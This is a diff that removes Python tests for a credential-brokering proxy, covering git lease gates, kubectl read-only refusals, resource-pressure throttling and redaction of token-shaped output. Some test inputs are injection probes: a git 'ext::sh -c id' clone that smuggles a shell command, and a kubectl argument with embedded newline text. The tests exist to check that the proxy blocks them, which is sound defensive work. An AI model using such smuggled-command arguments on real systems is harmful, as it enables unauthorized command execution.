         self.assertIsNotNone(git_argument_violation(["git", "commit", "-c", "HEAD"]))
 
 
-class _ExecRouteServer(unittest.TestCase):
-    """A proxy serving /v1/exec on loopback, with an empty policy."""
-
-    def setUp(self):
-        self.temp_dir = tempfile.TemporaryDirectory()
-        self.addCleanup(self.temp_dir.cleanup)
-        policy_path = Path(self.temp_dir.name) / "policy.json"
-        policy_path.write_text(
-            json.dumps({"blockedMessage": "blocked", "rules": []}), encoding="utf-8"
-        )
-        CredentialProxyHandler.policy = Policy.load(str(policy_path))
-        CredentialProxyHandler.executor = CommandExecutor(
-            timeout_seconds=5,
-            max_output_bytes=4096,
-            state_dir=str(Path(self.temp_dir.name) / "state"),
-            scoped_pool=None,
-        )
-        CredentialProxyHandler.max_request_bytes = 65536
-        self.server = ThreadingHTTPServer(("127.0.0.1", 0), CredentialProxyHandler)
-        threading.Thread(target=self.server.serve_forever, daemon=True).start()
-        self.addCleanup(self.server.server_close)
-        self.addCleanup(self.server.shutdown)
-
-    def post(self, payload):
-        request = urllib.request.Request(
-            f"http://127.0.0.1:{self.server.server_port}/v1/exec",
-            data=json.dumps(payload).encode("utf-8"),
-            headers={"Content-Type": "application/json"},
-            method="POST",
-        )
-        try:
-            with urllib.request.urlopen(request) as response:
-                return response.status, json.loads(response.read())
-        except urllib.error.HTTPError as error:
-            return error.code, json.loads(error.read())
-
-
-class GitLeaseGateWiringTest(_ExecRouteServer):
-    """The git gates over HTTP, through /v1/exec.
-
-    `/v1/exec` refuses `git` outright (`ExecRouteRefusesGitTest`), so these
-    put it back on the route to reach the gates behind that refusal: they are
-    what stands if `git` is ever admitted there again.
-    """
-
-    def setUp(self):
-        patcher = mock.patch.object(
-            credential_proxy,
-            "EXEC_ROUTE_EXECUTABLES",
-            (*credential_proxy.EXEC_ROUTE_EXECUTABLES, "git"),
-        )
-        patcher.start()
-        self.addCleanup(patcher.stop)
-        super().setUp()
-
-    def test_an_unleased_commit_comes_back_as_a_policy_block(self):
-        # The shim renders `SECURITY_POLICY_BLOCKED` as a refusal the agent can
-        # read and act on, rather than an unexplained proxy failure.
-        workspace = CredentialProxyHandler.executor.workspace_dir
-        status, body = self.post(
-            {"argv": ["git", "commit", "-m", "x"], "cwd": str(workspace)}
-        )
-        self.assertEqual(403, status)
-        self.assertEqual("blocked", body["status"])
-        self.assertEqual("SECURITY_POLICY_BLOCKED", body["code"])
-        self.assertEqual("git.workspace.lease", body["rule"])
-        self.assertIn("audit_report.py start", body["message"])
-
-    def test_a_refused_kubectl_write_carries_its_verb_and_render_flag(self):
-        status, body = self.post({"argv": ["kubectl", "scale", "deploy/x", "--replicas=3"], "cwd": "/tmp"})
-        self.assertEqual(403, status)
-        self.assertEqual("kubernetes.read-only", body["rule"])
-        self.assertEqual(["scale"], body["verb"], "the positional after the verb is the caller's and stays out of the body")
-        self.assertFalse(body["local_render"])
-        self.assertIs(True, body["write_refusal"])
-        status, body = self.post({"argv": ["kubectl", "create", "deployment", "x", "--image=y", "--dry-run=client"], "cwd": "/tmp"})
-        self.assertEqual(403, status)
-        self.assertEqual(["create"], body["verb"])
-        self.assertTrue(body["local_render"])
-        self.assertIs(False, body["write_refusal"])
-        status, body = self.post({"argv": ["kubectl", "rollout", "restart", "deploy/x\npolicy render: local"], "cwd": "/tmp"})
-        self.assertEqual(["rollout", "restart"], body["verb"])
-        status, body = self.post({"argv": ["kubectl", "certificate", "approve", "csr-tenant-b"], "cwd": "/tmp"})
-        self.assertEqual(["certificate", "approve"], body["verb"])
-        status, body = self.post({"argv": ["kubectl", "rollout", "csr-tenant-b", "deploy/x"], "cwd": "/tmp"})
-        self.assertEqual(["rollout"], body["verb"], "a word after a subcommand verb that is not a subcommand is the caller's")
-        status, body = self.post({"argv": ["kubectl", "cluster-info", "dump"], "cwd": "/tmp"})
-        self.assertEqual(["cluster-info", "dump"], body["verb"])
-        # Every multi-word verb the policy knows is in the vocabulary.
-        policy = credential_proxy.command_policy
-        for head, second in sorted(v for v in policy.KUBECTL_READ_VERBS | policy.KUBECTL_REFUSED_SUBCOMMANDS if len(v) > 1):
-            self.assertIn(second, credential_proxy._KUBECTL_SUBCOMMANDS[head], (head, second))
-
-    def test_a_config_flag_comes_back_as_a_policy_block(self):
-        # Refused before the lease check, and with its own rule id: an agent
-        # that gets "take a lease" back for `git -c` would take a lease and try
-        # again, which is a refusal that teaches the wrong lesson.
-        workspace = CredentialProxyHandler.executor.workspace_dir
-        status, body = self.post(
-            {
-                "argv": ["git", "-c", "protocol.ext.allow=always", "clone",
-                         "ext::sh -c id", "d"],
-                "cwd": str(workspace),
-            }
-        )
-        self.assertEqual(403, status)
-        self.assertEqual("SECURITY_POLICY_BLOCKED", body["code"])
-        self.assertEqual("git.argument.refused", body["rule"])
-
-    def test_an_unallowlisted_builtin_subcommand_comes_back_as_a_policy_block(self):
-        workspace = CredentialProxyHandler.executor.workspace_dir
-        status, body = self.post(
-            {"argv": ["git", "gc"], "cwd": str(workspace)}
-        )
-        self.assertEqual(403, status)
-        self.assertEqual("blocked", body["status"])
-        self.assertEqual("SECURITY_POLICY_BLOCKED", body["code"])
-        self.assertEqual("git.argument.refused", body["rule"])
-        self.assertIn("subcommand is not supported by the credential proxy", body["message"])
-
-    def test_a_leased_commit_reaches_the_executor(self):
-        workspace = (
-            CredentialProxyHandler.executor.workspace_dir / "gitops" / "t_card"
-        )
-        (workspace / "acme__fleet").mkdir(parents=True)
-        (workspace / ".lease").write_text('{"lease": "t_card"}', encoding="utf-8")
-        status, body = self.post(
-            {
-                "argv": ["git", "status", "--porcelain"],
-                "cwd": str(workspace / "acme__fleet"),
-            }
-        )
-        # git runs and fails on "not a repository" — what matters is that the
-        # gate let it through rather than answering 403 itself.
-        self.assertEqual(200, status)
-        self.assertEqual("completed", body["status"])
-
-    def test_an_alias_in_leased_repo_is_expanded_and_executed_over_v1_exec(self):
-        workspace = (
-            CredentialProxyHandler.executor.workspace_dir / "gitops" / "t_card"
-        )
-        repo_dir = workspace / "acme__fleet"
-        subprocess.run(["git", "init", "--quiet", str(repo_dir)], check=True)
-        subprocess.run(["git", "-C", str(repo_dir), "config", "alias.status-short", "status --porcelain"], check=True)
-        (workspace / ".lease").write_text('{"lease": "t_card"}', encoding="utf-8")
-
-        executed_argvs = []
-        original_execute = CredentialProxyHandler.executor.execute
-
-        def recording_execute(argv, **kwargs):
-            executed_argvs.append(argv)
-            return original_execute(argv, **kwargs)
-
-        with mock.patch.object(CredentialProxyHandler.executor, "execute", side_effect=recording_execute):
-            status, body = self.post(
-                {
-                    "argv": ["git", "status-short"],
-                    "cwd": str(repo_dir),
-                }
-            )
-        self.assertEqual(200, status)
-        self.assertEqual("completed", body["status"])
-        self.assertTrue(len(executed_argvs) > 0)
-        self.assertEqual(["git", "status", "--porcelain"], executed_argvs[0])
-
-
-class ExecRouteRefusesGitTest(_ExecRouteServer):
-    """`git` posted to /v1/exec never runs, leased workspace or not.
-
-    The broker's `git` carries its credential helper, so a read the lease gate
-    does not fence -- `ls-remote` of a private repository -- would answer under
-    the broker's credential. A sandbox reaches a repository through the verbs.
-    """
-
-    def assert_refused(self, argv, cwd):
-        status, body = self.post({"argv": argv, "cwd": cwd})
-        self.assertEqual(403, status)
-        self.assertEqual("executable.allowlist", body["rule"])
-
-    def test_a_read_the_lease_gate_does_not_fence_is_refused(self):
-        workspace = CredentialProxyHandler.executor.workspace_dir
-        self.assert_refused(
-            ["git", "ls-remote", "https://github.com/acme/private.git"], str(workspace)
-        )
-
-    def test_a_leased_command_is_refused_too(self):
-        workspace = (
-            CredentialProxyHandler.executor.workspace_dir / "gitops" / "t_card"
-        )
-        (workspace / "acme__fleet").mkdir(parents=True)
-        (workspace / ".lease").write_text('{"lease": "t_card"}', encoding="utf-8")
-        self.assert_refused(["git", "status", "--porcelain"], str(workspace / "acme__fleet"))
-        self.assertNotIn("git", credential_proxy.EXEC_ROUTE_EXECUTABLES)
-
-    def test_the_verbs_only_the_retired_workspace_ran_are_refused_as_before(self):
-        """`diff`, `grep` and `check-ref-format` left the git argument gate
-        with the content workspace. /v1/exec refuses `git` before that gate,
-        so the answer to them is the allowlist's, as it was."""
-        workspace = CredentialProxyHandler.executor.workspace_dir
-        for argv in (["git", "diff"], ["git", "grep", "x"], ["git", "check-ref-format", "refs/heads/main"]):
-            with self.subTest(argv=argv):
-                self.assertNotIn(argv[1], credential_proxy.ALLOWED_GIT_SUBCOMMANDS)
-                self.assert_refused(argv, str(workspace))
-
-
-class ResourcePressureRouteTest(unittest.TestCase):
-    """The resource watermark gate (#4333) as a caller meets it: over /v1/exec
-    and /v1/vcs/*, and on the watcher's Kubernetes reads."""
-
-    def setUp(self):
-        self.temp_dir = tempfile.TemporaryDirectory()
-        self.addCleanup(self.temp_dir.cleanup)
-        root = Path(self.temp_dir.name)
-        policy_path = root / "policy.json"
-        policy_path.write_text(json.dumps({"blockedMessage": "blocked", "rules": []}), encoding="utf-8")
-        CredentialProxyHandler.policy = Policy.load(str(policy_path))
-        CredentialProxyHandler.executor = CommandExecutor(
-            timeout_seconds=5,
-            max_output_bytes=4096,
-            state_dir=str(root / "state"),
-            scoped_pool=None,
-        )
-        stub_dir = root / "bin"
-        stub_dir.mkdir()
-        for exe in ("kubectl", "gcloud"):
-            stub = stub_dir / exe
-            stub.write_text("#!/bin/bash\necho pods\n", encoding="utf-8")
-            stub.chmod(0o755)
-            CredentialProxyHandler.executor.executables[exe] = str(stub)
-        CredentialProxyHandler.max_request_bytes = 65536
-        self.cgroup = root / "cgroup"
-        self.cgroup.mkdir()
-        (self.cgroup / "memory.max").write_text("1000\n")
-        self.set_memory_percent(86)
-        self.gate = credential_proxy.ResourceWatermarkGate(
-            credential_proxy.watermark_thresholds_from_env({}),
-            (credential_proxy.WatchedVolume("tmp", root / "tmp", 1000),),
-            cgroup_dir=self.cgroup,
-            tree_bytes=lambda path: 0,
-            retry_after=lambda low, high: 11,
-        )
-        CredentialProxyHandler.executor.watermark_gate = self.gate
-        CredentialProxyHandler.watermark_gate = self.gate
-        self.addCleanup(setattr, CredentialProxyHandler, "watermark_gate", None)
-        self.metrics = credential_proxy.ProxyMetrics()
-        self.addCleanup(setattr, CredentialProxyHandler, "metrics", CredentialProxyHandler.metrics)
-        CredentialProxyHandler.metrics = self.metrics
-        self.server = ThreadingHTTPServer(("127.0.0.1", 0), CredentialProxyHandler)
-        threading.Thread(target=self.server.serve_forever, daemon=True).start()
-        self.addCleanup(self.server.server_close)
-        self.addCleanup(self.server.shutdown)
-
-    def set_memory_percent(self, percent):
-        (self.cgroup / "memory.current").write_text(f"{percent * 10}\n")
-
-    def as_role(self, role):
-        authenticator = types.SimpleNamespace(
-            authenticates=True,
-            authenticate=lambda headers: credential_proxy.Principal(workload="system:serviceaccount:ns:caller", role=role),
-        )
-        patcher = mock.patch.object(CredentialProxyHandler, "authenticator", authenticator)
-        patcher.start()
-        self.addCleanup(patcher.stop)
-
-    def post(self, payload, path="/v1/exec"):
-        request = urllib.request.Request(
-            f"http://127.0.0.1:{self.server.server_port}{path}",
-            data=json.dumps(payload).encode("utf-8"),
-            headers={"Content-Type": "application/json"},
-            method="POST",
-        )
-        try:
-            with urllib.request.urlopen(request) as response:
-                return response.status, dict(response.headers), json.loads(response.read())
-        except urllib.error.HTTPError as error:
-            return error.code, dict(error.headers), json.loads(error.read())
-
-    def test_a_shell_caller_at_the_hard_watermark_is_answered_429_with_retry_after(self):
-        self.as_role(credential_proxy.CALLER_ROLE_SHELL)
-        with self.assertLogs(credential_proxy.LOGGER, level="WARNING") as logs:
-            status, headers, body = self.post({"argv": ["gcloud", "container", "clusters", "list"]})
-        self.assertEqual(429, status)
-        self.assertEqual("11", headers["Retry-After"])
-        self.assertEqual(
-            {"status": "busy", "code": "CREDENTIAL_PROXY_RESOURCE_PRESSURE", "retry_after": 11},
-            {key: body[key] for key in ("status", "code", "retry_after")},
-        )
-        self.assertIn("hard resource watermark (memory=86%)", body["error"])
-        self.assertIn("command refused under resource pressure request_id=", "\n".join(logs.output))
-        self.assertEqual(0, CredentialProxyHandler.executor.slots_in_use)
-        # The shell role is interactive to the executor's class caps (admission_class) and
-        # background to the gate (INTERACTIVE_ROLES); the counter carries the former.
-        self.assertIn(
-            'kubeagents_credential_proxy_admission_refusals_total{bound="pressure",class="interactive"} 1',
-            self.metrics.render(),
-        )
-        self.assertIn('status="busy"', self.metrics.render())
-
-    def test_a_session_caller_is_admitted_at_the_hard_watermark_and_everyone_under_it(self):
-        self.as_role(credential_proxy.CALLER_ROLE_SESSION)
-        status, headers, body = self.post({"argv": ["gcloud", "container", "clusters", "list"]})
-        self.assertEqual(200, status, body)
-        self.assertNotIn("Retry-After", headers)
-        self.set_memory_percent(50)
-        self.as_role(credential_proxy.CALLER_ROLE_SHELL)
-        status, _, body = self.post({"argv": ["gcloud", "container", "clusters", "list"]})
-        self.assertEqual(200, status, body)
-
-    def test_a_vcs_verb_at_the_hard_watermark_is_answered_429_before_its_body_is_read(self):
-        self.as_role(credential_proxy.CALLER_ROLE_SHELL)
-        with (
-            mock.patch.object(CredentialProxyHandler, "vcs", object(), create=True),
-            mock.patch.object(credential_proxy.vcs_broker, "route_table", return_value={"probe": lambda payload: {"ok": True}}),
-        ):
-            status, headers, body = self.post({}, path="/v1/vcs/probe")
-        self.assertEqual(429, status)
-        self.assertEqual("11", headers["Retry-After"])
-        self.assertEqual("CREDENTIAL_PROXY_RESOURCE_PRESSURE", body["code"])
-
-    def _watcher_handler(self, path):
-        handler = CredentialProxyHandler.__new__(CredentialProxyHandler)
-        handler.command = "GET"
-        handler.path = path
-        handler.headers = {}
-        handler.principal = credential_proxy.Principal(workload="system:serviceaccount:ns:gateway", role=credential_proxy.CALLER_ROLE_WATCHER)
-        handler.replies = []
-        handler._json = lambda status, payload, headers=None: handler.replies.append((status, payload, headers))
-        handler.endpoints_asked = []
-        handler._watcher_cluster_endpoint = lambda target, request_id: handler.endpoints_asked.append(target) or None
-        return handler
-
-    def test_a_vcs_request_refused_after_its_slot_wait_still_delivers_its_503_under_a_large_body(self):
-        # The queue refusal takes the same branch as the gate's, after a wait:
-        # the vcs route enters its slot before reading the body, and a wait
-        # that runs the whole of COMMAND_SLOT_WAIT_SECONDS ends after the
-        # request's own read deadline, counted from its first byte, has
-        # passed. The drain must then still read the body, under a deadline
-        # of its own, or its first read fails before any byte, the 503 is
-        # written over an unread body and the close resets a caller still
-        # sending the bundle. Drained, the 503 is framed on a connection kept
-        # open, and the next request on it is answered.
-        self.as_role(credential_proxy.CALLER_ROLE_SHELL)
-        body = json.dumps({"repository": "acme/fleet", "pad": "x" * _BODY_LARGER_THAN_SOCKET_BUFFERS}).encode("utf-8")
-
-        def wait_out_the_queue(*_args):
-            time.sleep(_SLOT_WAIT_PAST_THE_WINDOW_SECONDS)
-            raise credential_proxy.CommandSlotUnavailable("every slot is taken")
-
-        with (
-            mock.patch.object(credential_proxy, "KEEPALIVE_IDLE_SECONDS", _SHORT_IDLE_SECONDS),
-            mock.patch.object(CredentialProxyHandler, "vcs", mock.Mock()),
-            mock.patch.object(CredentialProxyHandler, "_request_slot", side_effect=wait_out_the_queue),
-            self.assertLogs(credential_proxy.LOGGER, level="WARNING"),
-        ):
-            request = (
-                b"POST /v1/vcs/publish HTTP/1.1\r\n"
-                b"Host: 127.0.0.1\r\n"
-                b"Content-Type: application/json\r\n"
-                b"Content-Length: " + str(len(body)).encode() + b"\r\n\r\n" + body
-            )
-            with socket.create_connection(("127.0.0.1", self.server.server_port), timeout=10) as client:
-                try:
-                    client.sendall(request)
-                    refusal = http.client.HTTPResponse(client)
-                    refusal.begin()
-                    payload = refusal.read()
-                except OSError as exc:
-                    self.fail(
-                        "the broker abandoned the connection instead of delivering its 503, "
-                        f"which reads to a caller as a dead broker: {exc}"
-                    )
-                self.assertEqual(503, refusal.status)
-                self.assertNotEqual("close", (refusal.getheader("Connection") or "").lower())
-                self.assertEqual("CREDENTIAL_PROXY_BUSY", json.loads(payload)["code"])
-                client.sendall(b"GET /healthz HTTP/1.1\r\nHost: 127.0.0.1\r\n\r\n")
-                probe = http.client.HTTPResponse(client)
-                probe.begin()
-                self.assertEqual((200, b'{"status":"ok"}'), (probe.status, probe.read()))
-
-    def test_a_vcs_request_admitted_after_its_slot_wait_reads_its_body_and_keeps_the_connection(self):
-        # The refusal above, admitted instead: the slot wait ends after the
-        # connection's window, counted from the request's first byte, has
-        # passed, and the body is then read under the route's own deadline,
-        # which runs from admission. Were the connection's deadline left
-        # armed, the first read would fail before any byte and the request
-        # would go unanswered. The body read is counted, so the answer is
-        # framed with no announced close, and the next request on the same
-        # connection is answered.
-        self.as_role(credential_proxy.CALLER_ROLE_SHELL)
-        pad = "x" * _BODY_LARGER_THAN_SOCKET_BUFFERS
-        body = json.dumps({"repository": "acme/fleet", "pad": pad}).encode("utf-8")
-
-        @contextlib.contextmanager
-        def admitted_after_the_window(*_args):
-            time.sleep(_SLOT_WAIT_PAST_THE_WINDOW_SECONDS)
-            yield
-
-        with (
-            mock.patch.object(credential_proxy, "KEEPALIVE_IDLE_SECONDS", _SHORT_IDLE_SECONDS),
-            mock.patch.object(CredentialProxyHandler, "vcs", mock.Mock()),
-            mock.patch.object(CredentialProxyHandler, "max_request_bytes", 2 * len(body)),
-            mock.patch.object(CredentialProxyHandler, "_request_slot", admitted_after_the_window),
-            mock.patch.object(
-                credential_proxy.vcs_broker,
-                "route_table",
-                return_value={"publish": lambda payload: {"padded": len(payload["pad"])}},
-            ),
-            mock.patch.object(credential_proxy.vcs_broker, "UNGATED_VERBS", frozenset({"publish"})),
-        ):
-            request = (
-                b"POST /v1/vcs/publish HTTP/1.1\r\n"
-                b"Host: 127.0.0.1\r\n"
-                b"Content-Type: application/json\r\n"
-                b"Content-Length: " + str(len(body)).encode() + b"\r\n\r\n" + body
-            )
-            with socket.create_connection(("127.0.0.1", self.server.server_port), timeout=10) as client:
-                try:
-                    client.sendall(request)
-                    answer = http.client.HTTPResponse(client)
-                    answer.begin()
-                    payload = answer.read()
-                except OSError as exc:
-                    self.fail(f"the admitted request went unanswered: {exc}")
-                self.assertEqual(200, answer.status)
-                self.assertEqual({"padded": len(pad)}, json.loads(payload))
-                self.assertNotEqual("close", (answer.getheader("Connection") or "").lower())
-                client.sendall(b"GET /healthz HTTP/1.1\r\nHost: 127.0.0.1\r\n\r\n")
-                probe = http.client.HTTPResponse(client)
-                probe.begin()
-                self.assertEqual((200, b'{"status":"ok"}'), (probe.status, probe.read()))
-
-    def test_a_watcher_list_at_the_hard_watermark_is_refused_and_a_watch_passes(self):
-        listing = self._watcher_handler("/v1/k8s/kagents-dev/us-central1/prod/api/v1/events?limit=500")
-        with self.assertLogs(credential_proxy.LOGGER, level="WARNING"):
-            listing._handle_watcher_k8s()
-        status, payload, headers = listing.replies[0]
-        self.assertEqual(HTTPStatus.TOO_MANY_REQUESTS, status)
-        self.assertEqual("CREDENTIAL_PROXY_RESOURCE_PRESSURE", payload["code"])
-        self.assertEqual({"Retry-After": "11"}, headers)
-        self.assertEqual([], listing.endpoints_asked)
-        watch = self._watcher_handler("/v1/k8s/kagents-dev/us-central1/prod/api/v1/events?watch=true&resourceVersion=1")
-        watch._handle_watcher_k8s()
-        self.assertEqual([], watch.replies)
-        self.assertEqual(1, len(watch.endpoints_asked))
-        self.set_memory_percent(50)
-        listing = self._watcher_handler("/v1/k8s/kagents-dev/us-central1/prod/api/v1/events?limit=500")
-        listing._handle_watcher_k8s()
-        self.assertEqual([], listing.replies)
-        self.assertEqual(1, len(listing.endpoints_asked))
-
-
-class ExecRouteTruncationReplyTest(unittest.TestCase):
-    """A cut reply says how much it kept and what the cap was, beside `truncated`."""
-
-    def setUp(self):
-        self.temp_dir = tempfile.TemporaryDirectory()
-        self.addCleanup(self.temp_dir.cleanup)
-        policy_path = Path(self.temp_dir.name) / "policy.json"
-        policy_path.write_text(json.dumps({"blockedMessage": "blocked", "rules": []}), encoding="utf-8")
-        CredentialProxyHandler.policy = Policy.load(str(policy_path))
-        CredentialProxyHandler.executor = CommandExecutor(
-            timeout_seconds=5,
-            max_output_bytes=4096,
-            state_dir=str(Path(self.temp_dir.name) / "state"),
-            scoped_pool=None,
-        )
-        CredentialProxyHandler.max_request_bytes = 65536
-        self.server = ThreadingHTTPServer(("127.0.0.1", 0), CredentialProxyHandler)
-        threading.Thread(target=self.server.serve_forever, daemon=True).start()
-        self.addCleanup(self.server.server_close)
-        self.addCleanup(self.server.shutdown)
-
-    def kubectl_that(self, body):
-        stub_dir = Path(self.temp_dir.name) / "bin"
-        stub_dir.mkdir(exist_ok=True)
-        stub = stub_dir / "kubectl"
-        stub.write_text(f"#!/bin/bash\n{body}\n", encoding="utf-8")
-        stub.chmod(0o755)
-        CredentialProxyHandler.executor.executables["kubectl"] = str(stub)
-
-    def post(self, argv):
-        request = urllib.request.Request(
-            f"http://127.0.0.1:{self.server.server_port}/v1/exec",
-            data=json.dumps({"requestId": "req-1", "argv": argv}).encode("utf-8"),
-            headers={"Content-Type": "application/json"},
-            method="POST",
-        )
-        with urllib.request.urlopen(request) as response:
-            return response.status, json.loads(response.read())
-
-    def test_a_cut_reply_carries_the_kept_count_and_the_cap(self):
-        self.kubectl_that("head -c 100000 /dev/zero | tr '\\0' a")
-        status, body = self.post(["kubectl", "get", "pods"])
-        self.assertEqual(200, status)
-        self.assertEqual((0, True, True), (body["exitCode"], body["truncated"], body["stdoutTruncated"]))
-        self.assertEqual((4096, 4096), (body["bytesWritten"], body["limit"]))
-        self.assertEqual(4096, len(body["stdout"]))
-
-    def test_a_cut_on_stderr_alone_says_the_payload_is_whole(self):
-        self.kubectl_that("printf ok; head -c 100000 /dev/zero | tr '\\0' e >&2")
-        status, body = self.post(["kubectl", "get", "pods"])
-        self.assertEqual(200, status)
-        self.assertEqual((True, False), (body["truncated"], body["stdoutTruncated"]))
-        self.assertEqual(("ok", 2), (body["stdout"], body["bytesWritten"]))
-
-    def test_a_whole_reply_carries_its_size_and_the_cap_too(self):
-        # Always present, so a caller reads the same two keys on every reply
-        # and sizes its next page from them without a cut first.
-        self.kubectl_that("echo pods")
-        status, body = self.post(["kubectl", "get", "pods"])
-        self.assertEqual(200, status)
-        self.assertEqual((0, False, False), (body["exitCode"], body["truncated"], body["stdoutTruncated"]))
-        self.assertEqual((len("pods\n"), 4096), (body["bytesWritten"], body["limit"]))
-
-
-# Synthetic tokens of shapes credential_shapes redacts, for the exec output tests.
-_REDACT_GITHUB_TOKEN = "ghp_SyntheticExecOutput0123456789abcdefGH"
-_REDACT_JWT = "eyJhbGciOiJSUzI1NiJ9.eyJzdWIiOiJzeW50aGV0aWMtZXhlYyJ9.c3ludGhldGljLWV4ZWMtc2ln"
-# The fragment length no part of a redacted token may survive at.
-_REDACT_FRAGMENT_CHARS = 8
-# The cap the exec output tests run under, small enough to cut cheaply.
-_REDACT_OUTPUT_CAP = 4096
-
-
-def _fragments(token):
-    return {token[start:start + _REDACT_FRAGMENT_CHARS] for start in range(len(token) - _REDACT_FRAGMENT_CHARS + 1)}
-
-
-class ExecOutputRedactionTest(unittest.TestCase):
-    """A session caller's exec output loses its credential shapes; the shell's is as captured.
-
-    A real CommandExecutor runs a stub kubectl, so the capture, the cap and the
-    decoding are the broker's own and only the redaction is under test.
-    """
-
-    def setUp(self):
-        self.temp_dir = tempfile.TemporaryDirectory()
-        self.addCleanup(self.temp_dir.cleanup)
-        policy_path = Path(self.temp_dir.name) / "policy.json"
-        policy_path.write_text(json.dumps({"blockedMessage": "blocked", "rules": []}), encoding="utf-8")
-        CredentialProxyHandler.policy = Policy.load(str(policy_path))
-        CredentialProxyHandler.executor = CommandExecutor(
-            timeout_seconds=5,
-            max_output_bytes=_REDACT_OUTPUT_CAP,
-            state_dir=str(Path(self.temp_dir.name) / "state"),
-            scoped_pool=None,
-        )
-        CredentialProxyHandler.max_request_bytes = 65536
-        CredentialProxyHandler.enforce_read_only = True
-        # Both roles run kubectl here, so one stub serves the comparison.
-        roles = mock.patch.dict(
-            credential_proxy.ROLE_EXECUTABLES,
-            {
-                credential_proxy.CALLER_ROLE_SESSION: frozenset({"kubectl", "gcloud"}),
-                credential_proxy.CALLER_ROLE_SHELL: frozenset({"kubectl", "gcloud"}),
-            },
-        )
-        roles.start()
-        self.addCleanup(roles.stop)
-        self.server = ThreadingHTTPServer(("127.0.0.1", 0), CredentialProxyHandler)
-        threading.Thread(target=self.server.serve_forever, daemon=True).start()
-        self.addCleanup(self.server.server_close)
-        self.addCleanup(self.server.shutdown)
-
-    def kubectl_that(self, body):
-        stub_dir = Path(self.temp_dir.name) / "bin"
-        stub_dir.mkdir(exist_ok=True)
-        stub = stub_dir / "kubectl"
-        stub.write_text(f"#!/bin/bash\n{body}\n", encoding="utf-8")
-        stub.chmod(0o755)
-        CredentialProxyHandler.executor.executables["kubectl"] = str(stub)
-
-    def post_as(self, role):
-        principal = credential_proxy.Principal(
-            workload="system:serviceaccount:ns:agent-a2a-session", uid="u", groups=(), role=role
-        )
-        request = urllib.request.Request(
-            f"http://127.0.0.1:{self.server.server_port}/v1/exec",
-            data=json.dumps({"argv": ["kubectl", "get", "configmap", "app"]}).encode("utf-8"),
-            headers={"Content-Type": "application/json"},
-            method="POST",
-        )
-        with mock.patch.object(CredentialProxyHandler, "_authenticated", return_value=principal):
-            with urllib.request.urlopen(request) as response:
-                return response.status, json.loads(response.read())
-
-    def test_a_session_callers_stdout_and_stderr_are_redacted(self):
-        self.kubectl_that(
-            f"printf 'data:\\n  token: {_REDACT_GITHUB_TOKEN}\\n  id: {_REDACT_JWT}\\n'; "
-            f"printf 'warning: {_REDACT_GITHUB_TOKEN}\\n' >&2"
-        )
-        with self.assertLogs(credential_proxy.LOGGER, level="INFO") as logs:
-            status, body = self.post_as(credential_proxy.CALLER_ROLE_SESSION)
-        self.assertEqual(200, status, body)
-        self.assertEqual("data:\n  token: [REDACTED]\n  id: [REDACTED]\n", body["stdout"])
-        self.assertEqual("warning: [REDACTED]\n", body["stderr"])
-        # The log says how many, never what.
-        self.assertTrue(any("command output redacted" in line and "shapes=3" in line for line in logs.output), logs.output)
-        for token in (_REDACT_GITHUB_TOKEN, _REDACT_JWT):
-            self.assertFalse(any(token in line for line in logs.output), logs.output)
-
-    def test_the_shells_output_is_returned_as_captured(self):
-        self.kubectl_that(f"printf 'token: {_REDACT_GITHUB_TOKEN}\\n'; printf '{_REDACT_JWT}' >&2")
-        status, body = self.post_as(credential_proxy.CALLER_ROLE_SHELL)
-        self.assertEqual(200, status, body)
-        self.assertEqual(f"token: {_REDACT_GITHUB_TOKEN}\n", body["stdout"])
-        self.assertEqual(_REDACT_JWT, body["stderr"])
-
-    def test_the_exit_code_and_the_reply_shape_are_kept(self):
-        self.kubectl_that(f"printf '{_REDACT_GITHUB_TOKEN}\\n'; exit 3")
-        _, shell = self.post_as(credential_proxy.CALLER_ROLE_SHELL)
-        _, session = self.post_as(credential_proxy.CALLER_ROLE_SESSION)
-        self.assertEqual((3, 3), (shell["exitCode"], session["exitCode"]))
-        self.assertEqual(sorted(shell), sorted(session))
-        # bytesWritten counts the command's own bytes, not the redacted text.
-        self.assertEqual(shell["bytesWritten"], session["bytesWritten"])
-        self.assertEqual("[REDACTED]\n", session["stdout"])
-
-    def test_a_token_the_cap_cuts_leaves_no_prefix_behind(self):
-        # The cap is applied as the command writes, so the bytes past it are
-        # never held and the redaction is carried across the cut instead: at
-        # every length the cap can leave of a token, nothing of it as long as
-        # a fragment survives.
-        for token in (_REDACT_GITHUB_TOKEN, _REDACT_JWT):
-            for kept in (_REDACT_FRAGMENT_CHARS, 12, 19, 30, len(token) - 1):
-                filler = _REDACT_OUTPUT_CAP - kept - 1
-                with self.subTest(token=token[:4], kept=kept):
-                    self.kubectl_that(
-                        f"head -c {filler} /dev/zero | tr '\\0' a; printf ' {token}\\n'; "
-                        f"head -c {filler} /dev/zero | tr '\\0' e >&2; printf ' {token}\\n' >&2"
-                    )
-                    _, shell = self.post_as(credential_proxy.CALLER_ROLE_SHELL)
-                    self.assertTrue(shell["stdout"].endswith(" " + token[:kept]), shell["stdout"][-40:])
-                    _, body = self.post_as(credential_proxy.CALLER_ROLE_SESSION)
-                    self.assertEqual((True, True), (body["truncated"], body["stdoutTruncated"]))
-                    self.assertEqual(_REDACT_OUTPUT_CAP, body["bytesWritten"])
-                    for stream in ("stdout", "stderr"):
-                        self.assertTrue(body[stream].endswith(" [REDACTED]"), body[stream][-40:])
-                        self.assertEqual([], sorted(f for f in _fragments(token) if f in body[stream]))
-
-    def assert_cut_tokens_redacted(self, body, kept):
-        # A command killed mid-write ends mid-token, as a capped one does: the
-        # prefix left is shorter than the shape and must not pass.
-        prefix = _REDACT_GITHUB_TOKEN[:kept]
-        for stream in ("stdout", "stderr"):
-            self.assertNotIn(prefix, body[stream], body[stream][-120:])
-        self.assertTrue(body["stdout"].endswith("token: [REDACTED]"), body["stdout"][-40:])
-        self.assertTrue(body["stderr"].startswith("warning: [REDACTED]"), body["stderr"][:80])
-
-    def test_a_token_a_timeout_cuts_leaves_no_prefix_behind(self):
-        kept = 12
-        CredentialProxyHandler.executor.timeout_seconds = 1
-        self.kubectl_that(
-            f"printf 'token: {_REDACT_GITHUB_TOKEN[:kept]}'; printf 'warning: {_REDACT_GITHUB_TOKEN[:kept]}' >&2; "
-            "exec sleep 30"
-        )
-        _, shell = self.post_as(credential_proxy.CALLER_ROLE_SHELL)
-        self.assertTrue(shell["timedOut"], shell)
-        self.assertTrue(shell["stdout"].endswith(_REDACT_GITHUB_TOKEN[:kept]), shell["stdout"][-40:])
-        _, body = self.post_as(credential_proxy.CALLER_ROLE_SESSION)
